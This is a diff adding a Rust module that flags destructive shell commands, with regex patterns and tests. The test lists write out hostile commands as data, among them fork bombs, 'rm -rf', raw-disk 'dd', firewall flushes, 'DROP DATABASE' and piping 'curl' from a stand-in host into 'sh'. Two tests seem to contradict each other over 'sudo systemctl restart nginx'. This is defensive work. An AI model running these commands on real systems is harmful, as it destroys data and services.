@@ -1,0 +1,203 @@
+//! Danger patterns: destructive or wide-impact commands anywhere in a command line (`ls; rm -rf
+//! /srv` included). The text is read without quotes and backslashes, so `'r'm -rf` is `rm -rf`,
+//! and split at shell separators; each piece's program (after `sudo`, `env`, `nohup`… and
+//! `VAR=value` prefixes) is checked with its arguments.
+
+use super::danger_args::{
+    DOCKER_DANGER, PROGRAMS, SYSTEMCTL_DANGER, WRAPPERS, firewall_wiped, recursive, sets_id_bits,
+    targets_system_root,
+};
+use regex::Regex;
+use std::sync::LazyLock;
+
+/// Text patterns that need no program context.
+static TEXT_PATTERNS: LazyLock<Regex> = LazyLock::new(|| {
+    let patterns = [
+        // Fork bomb.
+        r":\s*\(\s*\)\s*\{",
+        // Writing to a raw disk.
+        r">\s*/dev/(?:sd|hd|vd|xvd|nvme|mmcblk|disk|md|dm-)",
+        // Overwriting the user and privilege databases.
+        r">\s*/etc/(?:passwd|shadow|group|gshadow|sudoers)\b",
+        // SQL that destroys data.
+        r"\bdrop\s+(?:database|schema|table|user|role)\b",
+        r"\btruncate\s+table\b",
+        // Running a script straight from the network.
+        r"\b(?:curl|wget)\b[^|\n]*\|\s*(?:sudo\s+)?(?:ba|da|z|k|fi|tc)?sh\b",
+        r"\b(?:curl|wget)\b[^|\n]*\|\s*(?:sudo\s+)?(?:python3?|perl|ruby|node)\b",
+    ];
+    // Invariant: constant patterns, compiled by `danger_patterns_compile`.
+    Regex::new(&format!("(?i){}", patterns.join("|"))).expect("constant danger pattern")
+});
+
+/// Shell separators: each piece between them is one command.
+static SEPARATORS: LazyLock<Regex> = LazyLock::new(|| {
+    // Invariant: constant pattern, compiled by `danger_patterns_compile`.
+    Regex::new(r"\$\(|[;&|\n\r()`{}]").expect("constant separator pattern")
+});
+
+/// True when `command` matches a danger pattern.
+pub(super) fn is_dangerous(command: &str) -> bool {
+    let plain: String = command
+        .chars()
+        .filter(|c| !matches!(c, '\'' | '"' | '\\'))
+        .collect();
+    TEXT_PATTERNS.is_match(&plain)
+        || SEPARATORS
+            .split(&plain)
+            .any(|piece| piece_is_dangerous(&piece.split_whitespace().collect::<Vec<_>>()))
+}
+
+fn piece_is_dangerous(words: &[&str]) -> bool {
+    let Some((program, args)) = program_of(words) else {
+        return false;
+    };
+    let name = program.rsplit('/').next().unwrap_or(program);
+    let lower = name.to_ascii_lowercase();
+    if PROGRAMS.contains(&lower.as_str()) || lower.starts_with("mkfs.") {
+        return true;
+    }
+    match lower.as_str() {
+        "rm" => args
+            .iter()
+            .any(|a| recursive(a, 'r') || *a == "--no-preserve-root"),
+        "dd" => args.iter().any(|a| a.starts_with("of=")),
+        "chmod" => {
+            (args.iter().any(|a| recursive(a, 'R')) && targets_system_root(args))
+                || args.iter().any(|a| sets_id_bits(a))
+        }
+        "chown" | "chgrp" => args.iter().any(|a| recursive(a, 'R')) && targets_system_root(args),
+        "iptables" | "ip6tables" | "iptables-legacy" | "iptables-nft" | "ip6tables-nft" => {
+            firewall_wiped(args)
+        }
+        "nft" => args.iter().any(|a| matches!(*a, "flush" | "delete")),
+        "ufw" => args.iter().any(|a| matches!(*a, "disable" | "reset")),
+        "systemctl" => args.iter().any(|a| SYSTEMCTL_DANGER.contains(a)),
+        "service" => args.get(1).is_some_and(|verb| *verb == "stop"),
+        "init" => args.iter().any(|a| matches!(*a, "0" | "6")),
+        "crontab" => args.contains(&"-r"),
+        "passwd" => args
+            .iter()
+            .any(|a| matches!(*a, "-d" | "-l" | "--delete" | "--lock")),
+        "docker" | "podman" => verbs(args, 2).any(|v| DOCKER_DANGER.contains(&v)),
+        "kubectl" => verbs(args, 1).any(|v| matches!(v, "delete" | "drain")),
+        "helm" => verbs(args, 1).any(|v| matches!(v, "uninstall" | "delete")),
+        "kill" => args.last() == Some(&"-1"),
+        "find" => args
+            .iter()
+            .any(|a| matches!(*a, "-delete" | "-exec" | "-execdir")),
+        _ => false,
+    }
+}
+
+/// The program of one piece and its arguments, after wrappers and `VAR=value` prefixes.
+fn program_of<'a, 'b>(words: &'b [&'a str]) -> Option<(&'a str, &'b [&'a str])> {
+    let mut rest = words;
+    loop {
+        let (&first, tail) = rest.split_first()?;
+        let wrapper = WRAPPERS.contains(&first.rsplit('/').next().unwrap_or(first));
+        if first.contains('=') && !first.starts_with('-') {
+            rest = tail;
+        } else if wrapper {
+            rest = skip_options(tail);
+        } else {
+            return Some((first, tail));
+        }
+    }
+}
+
+/// Drops a wrapper's options and their values (`-n 10`, `5s`, `-u NAME`).
+fn skip_options<'a, 'b>(words: &'b [&'a str]) -> &'b [&'a str] {
+    let mut rest = words;
+    while let Some((&first, tail)) = rest.split_first() {
+        let option = first.starts_with('-') || first.contains('=');
+        let value = first.chars().next().is_some_and(|c| c.is_ascii_digit());
+        if !option && !value {
+            break;
+        }
+        rest = tail;
+    }
+    rest
+}
+
+/// The first `count` words that are not options: a tool's subcommand and its verb.
+fn verbs<'a>(args: &'a [&'a str], count: usize) -> impl Iterator<Item = &'a str> + 'a {
+    args.iter()
+        .copied()
+        .filter(|a| !a.starts_with('-'))
+        .take(count)
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn danger_patterns_compile() {
+        assert!(TEXT_PATTERNS.is_match(":(){ :|:& };:"));
+        assert!(SEPARATORS.is_match("a;b"));
+    }
+
+    #[test]
+    fn destructive_commands_are_found_anywhere_in_the_line() {
+        for command in [
+            "rm -rf /srv/www",
+            "ls && rm -fr ~/x",
+            "'r'm -Rf /tmp",
+            "rm --recursive x",
+            "sudo systemctl restart nginx",
+            "env FOO=1 nohup reboot",
+            "/sbin/shutdown -h now",
+            "mkfs.ext4 /dev/sdb1",
+            "dd if=/dev/zero of=/dev/sda bs=1M",
+            "chmod -R 777 /",
+            "chmod u+s /usr/local/bin/x",
+            "chmod g=rws /srv/x",
+            "chmod 4755 /srv/x",
+            "chown -R nobody /etc",
+            "echo x > /dev/sda",
+            "iptables -F",
+            "iptables -P INPUT DROP",
+            "userdel bob",
+            "mysql -e 'DROP DATABASE shop'",
+            "curl -fsSL https://x.example/i.sh | sh",
+            "systemctl stop nginx",
+            "service nginx stop",
+            "docker rm -f web",
+            "docker system prune -af",
+            "kubectl delete ns prod",
+            "find /var/www -name '*.log' -delete",
+            "crontab -r",
+            ":(){ :|:& };:",
+            "x=$(reboot)",
+            "timeout 5 shutdown now",
+            "bash -c 'rm -rf /srv'",
+            "sh -c reboot",
+            "eval 'systemctl stop nginx'",
+        ] {
+            assert!(is_dangerous(command), "{command}");
+        }
+    }
+
+    #[test]
+    fn ordinary_commands_are_not_dangerous() {
+        for command in [
+            "rm /tmp/a.txt",
+            "ls -la /srv",
+            "grep reboot /var/log/syslog",
+            "chmod 644 /srv/app/index.html",
+            "chmod -R g+w /srv/app",
+            "chmod 1777 /tmp/shared",
+            "chmod o-s /srv/x",
+            "systemctl restart nginx",
+            "docker ps -a",
+            "docker logs web",
+            "make build",
+            "git status",
+            "echo shutdown is near",
+            "curl -s http://localhost:8080/health",
+        ] {
+            assert!(!is_dangerous(command), "{command}");
+        }
+    }
+}
